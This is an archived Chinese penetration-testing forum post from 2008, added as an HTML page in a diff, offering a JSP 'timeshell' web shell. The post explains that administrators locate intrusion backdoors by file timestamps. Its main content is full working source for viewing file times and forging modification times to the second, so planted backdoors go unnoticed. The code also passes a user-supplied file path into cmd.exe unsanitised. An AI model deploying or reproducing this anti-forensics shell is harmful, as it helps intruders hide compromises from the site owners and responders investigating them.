@@ -1,0 +1,242 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>JSP 修改 文件修改时间的小SHELL</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>JSP 修改 文件修改时间的小SHELL</h1>
+
+<div class="meta">
+
+作者：oldjun
+
+<br>
+
+发布时间：2008-11-27 17:13:27
+
+<br>
+
+浏览：3063
+
+&nbsp;&nbsp;
+
+评论：0
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">JSP 修改 文件修改时间的小SHELL</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2008-11-27 17:13:27</span>
+<span class="meta_comments"><a href="articles-1294.html#comments">0</a></span>
+                        <span class="meta_author"><a href="members-profile-55.html" title="oldjun" rel="author" class="article-meta-data"><i class="fa fa-user"></i>oldjun</a></span>
+                        <span class="meta_eyes">3063</span>
+                                                                    </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap">很多网站的管理员通过查看文件的修改时间定位被入侵后流下的网马与后门，因此修改文件的创建与修改时间可以有效的预防后门的泄露。<br>
+<br>
+昨天研究了下，JSP只提供了修改“文件修改时间”的接口，却没有提供修改“文件创建时间”的接口，因此貌似只能修改“文件修改时间”，kj021320的JSP SHELL有这个功能，不过只能修改年月日，而且昨晚我遇到的RESIN 2.1.9 运行不了kj021320的那个SHELL，于是决定自己写个小的shell！<br>
+<br>
+主要功能：<br>
+<div class="quote"><blockquote>1.文件的时间属性查看，包括修改时间与创建时间；<br>
+2.文件修改时间的修改，精确到秒；</blockquote></div><br>
+
+<br>
+代码如下：<br>
+(Apache Tomcat/6.0.18下运行通过！)<div id="code0"><pre><code class="java">&lt;%@ page import="java.io.*" %&gt;<br>
+&lt;%@ page import="java.util.*, java.text.*" %&gt;<br>
+&lt;%@ page language="java" import="java.util.Enumeration" contentType="text/html; charset=GB2312"%&gt;<br>
+<br>
+&lt;html&gt;<br>
+&lt;head&gt;<br>
+&lt;title&gt;JSP timeshell by oldjun&lt;/title&gt;<br>
+&lt;meta http-equiv="Content-Type" content="text/html; charset=gb2312"&gt;&lt;/head&gt;<br>
+&lt;body&gt;<br>
+&lt;H1&gt;JSP timeshell by oldjun&lt;/H1&gt;<br>
+&lt;%!<br>
+public static String getFileCreateDate(File _file) {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;File file = _file;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;try {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;Process ls_proc = Runtime.getRuntime().exec("cmd.exe /c dir \"" + file.getAbsolutePath() + "\" /tc");<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;BufferedReader br = new BufferedReader(new InputStreamReader(ls_proc.getInputStream()));<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;for (int i = 0; i &lt; 5; i++) {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; br.readLine();<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;}<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;String stuff = br.readLine();<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;StringTokenizer st = new StringTokenizer(stuff);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;String dateC = st.nextToken();<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;String time = st.nextToken();<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;String datetime = dateC.concat(" "+time);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;br.close();<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;return datetime;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;} catch (Exception e) {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;return null;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;}<br>
+&nbsp; &nbsp; }<br>
+String folderReplace(String folder){<br>
+&nbsp; &nbsp; return folder.replace('\\','/');<br>
+}<br>
+%&gt;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; <br>
+&lt;%<br>
+String action = null;<br>
+if (request.getParameter("action") == null)<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; action = "main";<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;else <br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; action = (String)request.getParameter("action");<br>
+if (action.equals("main")) {<br>
+%&gt;<br>
+&lt;form name= form1 method="post" action="?action=getinfo"&gt;<br>
+filepath:&lt;input name="file" type="text" size="100" /&gt;&lt;br&gt;(for instance C:/Program Files/Apache Software Foundation/Tomcat 6.0/webapps/ROOT/time.jsp)&lt;br&gt;<br>
+&lt;input type="submit" name="Button" value="getinfo"/&gt;<br>
+&lt;/form&gt;<br>
+&lt;%<br>
+}else if (action.equals("getinfo")) {<br>
+String filepath = folderReplace(request.getParameter("file"));<br>
+File file = new File(filepath);<br>
+if(!file.exists()){<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;out.println("&lt;script lanugage=\"javascript\"&gt;alert(\"file:"+filepath+" not find!\");history.back();&lt;/script&gt;");&nbsp; &nbsp;<br>
+&nbsp; &nbsp; }<br>
+%&gt;<br>
+filepath:&lt;br&gt;<br>
+&lt;%=filepath%&gt;&lt;br&gt;&lt;br&gt;<br>
+lastModifiedtime:&lt;br&gt;<br>
+&lt;%=new Date(file.lastModified())%&gt;&lt;br&gt;&lt;br&gt;<br>
+Createtime:&lt;br&gt;<br>
+&lt;%<br>
+String Createtime=getFileCreateDate(file);<br>
+out.println(Createtime);<br>
+%&gt;&lt;br&gt;&lt;br&gt;<br>
+now:&lt;br&gt;<br>
+&lt;%<br>
+Date myDate = new Date();<br>
+out.println(myDate.toLocaleString());<br>
+%&gt;<br>
+&lt;form name= form2 method="post" action="?action=change"&gt;<br>
+&lt;input name="year" type="text" size="10"/&gt;year<br>
+&lt;input name="month" type="text" size="10"/&gt;month<br>
+&lt;input name="day" type="text" size="10"/&gt;day<br>
+&lt;input name="hour" type="text" size="10"/&gt;hour<br>
+&lt;input name="min" type="text" size="10"/&gt;minute<br>
+&lt;input name="sec" type="text" size="10"/&gt;second<br>
+&lt;input name="file" type="hidden" value="&lt;%=filepath%&gt;" /&gt;&lt;br&gt;<br>
+&lt;input type="submit" name="Button" value="change"/&gt;<br>
+&lt;/form&gt;<br>
+&lt;%<br>
+}else if (action.equals("change")) {<br>
+String url="?action=main";<br>
+String filepath = folderReplace(request.getParameter("file"));<br>
+String year = request.getParameter("year");<br>
+String month = request.getParameter("month");<br>
+String day = request.getParameter("day");<br>
+String hour = request.getParameter("hour");<br>
+String min = request.getParameter("min");<br>
+String sec = request.getParameter("sec");<br>
+File file = new File(filepath);<br>
+Calendar calendar=Calendar.getInstance();<br>
+calendar.set(Integer.parseInt(year),Integer.parseInt(month),Integer.parseInt(day),Integer.parseInt(hour),Integer.parseInt(min),Integer.parseInt(sec));<br>
+if(file.setLastModified(calendar.getTimeInMillis()))<br>
+out.println("&lt;script lanugage=\"javascript\"&gt;alert(\"file date change success!\");location.href=\""+url+"\";&lt;/script&gt;");<br>
+else<br>
+out.println("&lt;script lanugage=\"javascript\"&gt;alert(\"time error!\");history.back();&lt;/script&gt;"); <br>
+}<br>
+%&gt;<br>
+&lt;/body&gt;<br>
+&lt;/html&gt;</code></pre></div></div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Penetration-articles.html">渗透测试</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/00/00/55_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-55.html"><span class="gif_sparkles" style="color: #000000; text-shadow: 2px 2px 5px #00FF00; font-weight: 800;">oldjun</span></a><span class="posts">132篇文章</span><span class="posts">575篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
